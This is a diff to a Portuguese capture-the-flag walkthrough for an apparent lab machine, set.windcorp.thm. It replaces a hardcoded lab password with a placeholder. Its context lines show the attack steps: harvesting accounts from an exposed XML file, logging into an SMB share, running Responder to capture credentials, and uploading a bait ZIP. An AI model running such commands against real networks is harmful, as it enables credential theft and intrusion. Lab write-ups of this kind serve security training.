@@ -14,10 +14,10 @@ curl -sk --resolve set.windcorp.thm:443:<IP> \
   https://set.windcorp.thm/assets/data/users.xml
 ```
 
-Entre as contas exibidas, teste `myrtleowe` com a senha `Passw@rd` no compartilhamento `Files`. Liste e leia os arquivos da pasta antes de avançar:
+Entre as contas exibidas, teste `myrtleowe` com a senha indicada no XML no compartilhamento `Files`. Liste e leia os arquivos da pasta antes de avançar:
 
 ```bash
-smbclient //<IP>/Files -U 'myrtleowe%Passw@rd' -c 'ls; get Info.txt /tmp/set-info.txt'
+smbclient //<IP>/Files -U 'myrtleowe%<SENHA_MYRTLE>' -c 'ls; get Info.txt /tmp/set-info.txt'
 cat /tmp/set-info.txt
 ```
 
@@ -46,7 +46,7 @@ sudo responder -I tun0
 Em outro terminal, envie o ZIP ao compartilhamento:
 
 ```bash
-smbclient //<IP>/Files -U 'myrtleowe%Passw@rd' \
+smbclient //<IP>/Files -U 'myrtleowe%<SENHA_MYRTLE>' \
   -c 'put set-review.zip set-review.zip'
 ```
 
